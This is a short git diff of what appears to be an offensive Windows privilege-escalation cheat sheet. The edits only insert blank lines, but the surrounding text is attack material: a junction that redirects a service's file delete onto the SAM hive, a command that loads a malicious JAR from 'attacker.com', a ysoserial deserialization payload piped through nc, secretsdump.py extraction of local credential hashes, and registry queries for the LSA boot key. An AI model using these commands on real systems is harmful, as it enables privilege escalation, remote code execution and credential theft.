@@ -42,6 +42,7 @@ VPN clients/security agents expose local RPC w/ weak caller validation → chain
 **B: Arb file delete via symlink race** — service deletes during update/cleanup; junction redirects to arbitrary file.
 
 **C: Delete + Restore = Write primitive:**
+
 ```cmd
 :: Junction redirecting service's delete target to system file
 CreateMountPoint.exe C:\ProgramData\<agent>\temp C:\Windows\System32\config\SAM
@@ -86,6 +87,7 @@ run addURL http://attacker.com/malicious.jar
 ```
 
 Deserialization fallback:
+
 ```bash
 java -jar ysoserial.jar CommonsCollections6 'id' | nc localhost 5555
 ```
@@ -110,6 +112,7 @@ secretsdump.py -system sys.hiv -sam sam.hiv -security sec.hiv LOCAL
 ```
 
 **Boot key w/o SYSTEM hive dump** (encoded in registry key class names):
+
 ```bash
 reg query "HKLM\SYSTEM\CurrentControlSet\Control\Lsa\JD"
 reg query "HKLM\SYSTEM\CurrentControlSet\Control\Lsa\Skew1"
